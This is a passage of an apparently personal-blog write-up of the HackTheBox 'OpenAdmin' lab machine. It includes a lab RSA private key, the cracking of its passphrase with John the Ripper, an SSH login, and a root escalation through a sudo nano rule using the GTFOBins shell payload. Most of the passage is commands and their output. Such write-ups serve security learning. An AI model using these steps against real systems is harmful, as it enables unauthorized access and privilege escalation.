+6xaubNKhDJKs/6YJVEHtYyFbYSbtYt4lsoAyM8w+pTPVa3LRWnGykVR5g79b7lsJ
+ZnEPK07fJk8JCdb0wPnLNy9LsyNxXRfV3tX4MRcjOXYZnG2Gv8KEIeIXzNiD5/Du
+y8byJ/3I3/EsqHphIHgD3UfvHy9naXc/nLUup7s0+WAZ4AUx/MJnJV2nN8o69JyI
+9z7V9E4q/aKCh/xpJmYLj7AmdVd4DlO0ByVdy0SJkRXFaAiSVNQJY8hRHzSS7+k4
+piC96HnJU+Z8+1XbvzR93Wd3klRMO7EesIQ5KKNNU8PpT+0lv/dEVEppvIDE/8h/
+/U1cPvX9Aci0EUys3naB6pVW8i/IY9B6Dx6W4JnnSUFsyhR63WNusk9QgvkiTikH
+40ZNca5xHPij8hvUR2v5jGM/8bvr/7QtJFRCmMkYp7FMUB0sQ1NLhCjTTVAFN/AZ
+fnWkJ5u+To0qzuPBWGpZsoZx5AbA4Xi00pqqekeLAli95mKKPecjUgpm+wsx8epb
+9FtpP4aNR8LYlpKSDiiYzNiXEMQiJ9MSk9na10B5FFPsjr+yYEfMylPgogDpES80
+X1VZ+N7S8ZP+7djB22vQ+/pUQap3PdXEpg3v6S4bfXkYKvFkcocqs8IivdK1+UFg
+S33lgrCM4/ZjXYP2bpuE5v6dPq+hZvnmKkzcmT1C7YwK1XEyBan8flvIey/ur/4F
+FnonsEl16TZvolSt9RH/19B7wfUHXXCyp9sG8iJGklZvteiJDG45A4eHhz8hxSzh
+Th5w5guPynFv610HJ6wcNVz2MyJsmTyi8WuVxZs8wxrH9kEzXYD/GtPmcviGCexa
+RTKYbgVn4WkJQYncyC0R1Gv3O8bEigX4SYKqIitMDnixjM6xU0URbnT1+8VdQH7Z
+uhJVn1fzdRKZhWWlT+d+oqIiSrvd6nWhttoJrjrAQ7YWGAm2MBdGA/MxlYJ9FNDr
+1kxuSODQNGtGnWZPieLvDkwotqZKzdOg7fimGRWiRv6yXo5ps3EJFuSU1fSCv2q2
+XGdfc8ObLC7s3KZwkYjG82tjMZU+P5PifJh6N0PqpxUCxDqAfY+RzcTcM/SLhS79
+yPzCZH8uWIrjaNaZmDSPC/z+bWWJKuu4Y1GCXCqkWvwuaGmYeEnXDOxGupUchkrM
++4R21WQ+eSaULd2PDzLClmYrplnpmbD7C7/ee6KDTl7JMdV25DM9a16JYOneRtMt
+qlNgzj0Na4ZNMyRAHEl1SF8a72umGO2xLWebDoYf5VSSSZYtCNJdwt3lF7I8+adt
+z0glMMmjR2L5c2HdlTUt5MgiY8+qkHlsL6M91c4diJoEXVh+8YpblAoogOHHBlQe
+K1I1cqiDbVE/bmiERK+G4rqa0t7VQN6t2VWetWrGb+Ahw/iMKhpITWLWApA3k9EN
+-----END RSA PRIVATE KEY-----
+&lt;/pre&gt;&lt;html&gt;
+&lt;h3&gt;Don't forget your "ninja" password&lt;/h3&gt;
+Click here to logout &lt;a href="logout.php" tite = "Logout"&gt;Session
+&lt;/html&gt;</code></pre>
+
+                <h3>Cracking the key passphrase</h3>
+
+                <p>I save the key to <code>id_rsa</code>. It is encrypted (<code>Proc-Type: 4,ENCRYPTED</code>), so SSH asks for a passphrase, and neither of <code>jimmy</code>'s passwords unlocks it:</p>
+
+                <pre><code>[OpenAdmin] chmod 600 id_rsa
+[OpenAdmin] ssh -i id_rsa joanna@10.129.88.124
+Enter passphrase for key 'id_rsa':
+Enter passphrase for key 'id_rsa':
+Enter passphrase for key 'id_rsa':
+
+[OpenAdmin]</code></pre>
+
+                <p>A legacy PEM key like this derives its AES key from the passphrase with a single MD5 round, so <code>ssh2john</code> plus <code>rockyou</code> is quick. The "ninja" hint on the page fits the result:</p>
+
+                <pre><code>[OpenAdmin] python3 ~/Documents/tools/john/run/ssh2john.py id_rsa &gt; id_rsa.hash
+[OpenAdmin] ~/Documents/tools/john/run/john --wordlist=/usr/share/wordlists/rockyou.txt id_rsa.hash
+Using default input encoding: UTF-8
+Loaded 1 password hash (SSH, SSH private key [MD5/bcrypt-pbkdf/[3]DES/AES 32/64])
+Cost 1 (KDF/cipher [0:MD5/AES 1:MD5/[3]DES 2:bcrypt-pbkdf/AES]) is 0 for all loaded hashes
+Cost 2 (iteration count) is 1 for all loaded hashes
+Will run 12 OpenMP threads
+Press 'q' or Ctrl-C to abort, 'h' for help, almost any other key for status
+bloodninjas      (id_rsa)
+1g 0:00:00:01 DONE (2026-10-27 12:09) 0.5917g/s 5666Kp/s 5666Kc/s 5666KC/s bloodofgod..bloodlove4
+Use the "--show" option to display all of the cracked passwords reliably
+Session completed
+[OpenAdmin]</code></pre>
+
+                <p>With the passphrase <code>bloodninjas</code> I log in as <code>joanna</code> and the user flag is in her home:</p>
+
+                <pre><code>[OpenAdmin] ssh -i id_rsa joanna@10.129.88.124
+Enter passphrase for key 'id_rsa':
+Welcome to Ubuntu 18.04.3 LTS (GNU/Linux 4.15.0-70-generic x86_64)
+
+ * Documentation:  https://help.ubuntu.com
+ * Management:     https://landscape.canonical.com
+ * Support:        https://ubuntu.com/advantage
+
+  System information as of Tue Oct 27 15:09:46 UTC 2026
+
+  System load:  0.0               Processes:             187
+  Usage of /:   31.0% of 7.81GB   Users logged in:       1
+  Memory usage: 15%               IP address for ens160: 10.129.88.124
+  Swap usage:   0%
+
+
+ * Canonical Livepatch is available for installation.
+   - Reduce system reboots and improve kernel security. Activate at:
+     https://ubuntu.com/livepatch
+
+39 packages can be updated.
+11 updates are security updates.
+
+Failed to connect to https://changelogs.ubuntu.com/meta-release-lts. Check your Internet connection or proxy settings
+
+
+Last login: Tue Jul 27 06:12:07 2021 from 10.10.14.15
+joanna@openadmin:~$ id
+uid=1001(joanna) gid=1001(joanna) groups=1001(joanna),1002(internal)
+joanna@openadmin:~$ ls -la
+total 36
+drwxr-x--- 5 joanna joanna 4096 Jul 27  2021 .
+drwxr-xr-x 4 root   root   4096 Nov 22  2019 ..
+lrwxrwxrwx 1 joanna joanna    9 Nov 22  2019 .bash_history -&gt; /dev/null
+-rw-r--r-- 1 joanna joanna  220 Nov 22  2019 .bash_logout
+-rw-r--r-- 1 joanna joanna 3771 Nov 22  2019 .bashrc
+drwx------ 2 joanna joanna 4096 Jul 27  2021 .cache
+drwx------ 3 joanna joanna 4096 Nov 22  2019 .gnupg
+-rw-r--r-- 1 joanna joanna  807 Nov 22  2019 .profile
+drwx------ 2 joanna joanna 4096 Nov 23  2019 .ssh
+-r-------- 1 joanna joanna   33 Oct 27 14:19 user.txt</code></pre>
+
+                <h3>joanna to root: sudo nano</h3>
+
+                <p><code>joanna</code> can run <code>nano</code> on <code>/opt/priv</code> as root with no password, which explains the empty file found earlier:</p>
+
+                <pre><code>joanna@openadmin:~$ sudo -l
+Matching Defaults entries for joanna on openadmin:
+    env_keep+="LANG LANGUAGE LINGUAS LC_* _XKB_CHARSET", env_keep+="XAPPLRESDIR XFILESEARCHPATH XUSERFILESEARCHPATH", secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin, mail_badpass
+
+User joanna may run the following commands on openadmin:
+    (ALL) NOPASSWD: /bin/nano /opt/priv
+joanna@openadmin:~$</code></pre>
+
+                <p>Restricting the file argument does not restrict the editor. <code>nano</code> has a built-in <strong>Execute Command</strong> feature (<code>^R</code> Read File, then <code>^X</code>) that runs a shell command and inserts its output into the buffer, and that command runs as whoever runs <code>nano</code>, here root. The <a href="https://gtfobins.github.io/gtfobins/nano/">GTFOBins</a> payload is <code>reset; sh 1&gt;&amp;0 2&gt;&amp;0</code>: <code>reset</code> restores the terminal that <code>nano</code> has in raw mode, and the redirections point the shell's stdout and stderr at the terminal (its stdin) instead of the pipe <code>nano</code> reads into the buffer, so I get an interactive shell. I run <code>sudo /bin/nano /opt/priv</code>, press <code>^R</code> then <code>^X</code>, and enter the payload:</p>
+
+                <pre><code>Command to execute: reset; sh 1&gt;&amp;0 2&gt;&amp;0#
+#  Get Help                                                                                                                             ^X Read File
+#  Cancel                                                                                                                               M-F New Buffer
+#
+#
+#
+#
+# id
+uid=0(root) gid=0(root) groups=0(root)
+#
+# ls -la /root
+total 36
+drwx------  6 root root 4096 Oct 27 14:19 .
+drwxr-xr-x 24 root root 4096 Aug 17  2021 ..
+lrwxrwxrwx  1 root root    9 Nov 21  2019 .bash_history -&gt; /dev/null
+-rw-r--r--  1 root root 3106 Apr  9  2018 .bashrc
+drwx------  2 root root 4096 Aug 17  2021 .cache
+drwx------  3 root root 4096 Nov 21  2019 .gnupg
+drwxr-xr-x  3 root root 4096 Aug 17  2021 .local
+-rw-r--r--  1 root root  148 Aug 17  2015 .profile
+-r--------  1 root root   33 Oct 27 14:19 root.txt
+drwx------  2 root root 4096 Nov 21  2019 .ssh</code></pre>
+
+                <div class="article-eof">
+                    <div class="eof-line">─────────────────────────────────────</div>
+                    <div class="eof-title">HackTheBox // OpenAdmin</div>
+                    <div class="eof-author">ribeir.in</div>
+                    <div class="eof-line">─────────────────────────────────────</div>
+                </div>
+            </article>
+
+        </main>
+
+        <div data-component="footer" data-base-path="../../"></div>
+    </div>
+
+    <script src="../../js/main.js"></script>
+</body>
+</html>
